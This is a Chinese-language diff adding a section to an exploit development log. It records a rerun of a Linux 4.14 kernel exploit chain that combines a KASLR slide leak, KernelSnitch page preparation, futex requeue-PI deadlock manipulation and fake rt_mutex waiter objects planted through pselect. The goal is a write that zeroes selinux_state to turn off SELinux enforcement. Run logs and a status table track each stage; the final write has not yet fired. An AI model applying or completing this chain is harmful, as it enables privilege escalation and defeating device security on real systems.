@@ -1084,3 +1084,65 @@ skb payload: write_pc=0xffffff8830ea1b01 right=0 left=0 zero=1 mode=7
 `util.c` 的零写形状、`target.h` 的 `shift`、状态门控、KernelSnitch 修复）。
 下次若要继续，最短的路径是内核打点三行 `pr_err`；
 否则应转其它写原语 / 其它 CVE。已有的泄漏与页能力可完整复用。
+
+## 14. 完整链路重跑：载体首次完全成功（success=1）
+
+按 13 节的全部修正（`shift=-6`、页内零写形状、`STACK_ZERO_WRITE`）
+重跑完整 exploit，日志节选：
+
+```
+[*] kernel: 4.14.190-perf
+[+] offsets matched: 4.14.190-perf
+[*] image delta = 0xfffffffffffff800
+[*] slide=0xdaba00000 kaslr_base=0xffffff8db3a80000
+[*] [1/4] SELinux -> permissive
+[*]       target=0xffffff8db62a1b08 (kaslr_base+0x2821b08)
+[*] prepare_kernel_page ok attempt=1
+[*] requeue gate: owner(tid=20814) blocked=1 waiter(tid=20813) blocked=1
+[*] requeue_pi returned ret=-1 errno=35
+[*] waiter requeue_pi returned ret=-1 errno=110
+[*] pselect route setup shift=-6 page=ffffffd39ecf8000
+    fake_lock=ffffffd39ecf9350 fake_w0=ffffffd39ecfa220 fake_task=ffffffd39ecfb200
+[*] consumer sched_setattr(tid=20813 nice=19) ret=0
+[*] pselect route done calls=1 success=1 step=0 errno=0     ← ★ 首次
+[-] enforce=1, retrying
+```
+
+### 14.1 每一环的状态
+
+| 环节 | 数值 | 状态 |
+|:--|:--|:--:|
+| KASLR slide | `0xdaba00000`，2 MB 对齐 | ✅ |
+| KernelSnitch | `prepare_kernel_page ok attempt=1` | ✅ |
+| 双方阻塞门控 | `blocked=1 / blocked=1` | ✅ |
+| `FUTEX_CMP_REQUEUE_PI` | `ret=-1 errno=35` = **EDEADLK** | ✅ |
+| waiter 返回 | `errno=110` = ETIMEDOUT（`ret≠0` → 跳过 `unqueue_me_pi`） | ✅ |
+| `pselect` 载体 | **`success=1 step=0 errno=0`** | ✅ **首次完全成功** |
+| `fake_lock` → `waiter->lock` | `out2 = page+0x1350` | ✅ |
+| `fake_task` → `waiter->task` | word 6 | ✅ |
+| `fake_w0` → `prerequeue_top_waiter` | `fake_lock->waiters.rb_leftmost` | ✅ |
+| `sched_setattr` 链触发 | `ret=0` | ✅ |
+| **`rb_erase` → `*(selinux_state)=0`** | `enforce=1` | ❌ |
+
+### 14.2 这证明什么
+
+`success=1 step=0 errno=0` 意味着 `pselect` 返回 0、`fd_set` 完整拷贝进内核栈、
+没有任何 EFAULT。**载体层从此可以认为完全打通。**
+
+而 `fake_lock` / `fake_task` / `fake_w0` 三个来自 KernelSnitch 的页对象，
+全部被精确填进了 `rt_waiter` 的对应字段。
+
+**所以 KernelSnitch 的数据确实被用上了** —— 不是"拿不到"或"用不了"，
+而是它们填好之后，最后启动 `rb_erase` 的那句内核调用没有发生。
+
+### 14.3 剩下的唯一未知
+
+```
+信息层  ✅ 符号 / slide / 栈几何 / 页获取
+载体层  ✅ rt_waiter 定位 / shift / 字段落点 / pselect 成功
+写原语  ❌ rb_erase 未触发
+```
+
+`rb_erase` 的调用条件在 `rt_mutex_adjust_prio_chain()` 的 `[11]` 之后，
+涉及 `requeue` 取值、`task_has_pi_waiters`、分支选择 —— 这些在用户态
+无法观测。三行 `pr_err` 即可定死，但该设备的 boot 不可刷。
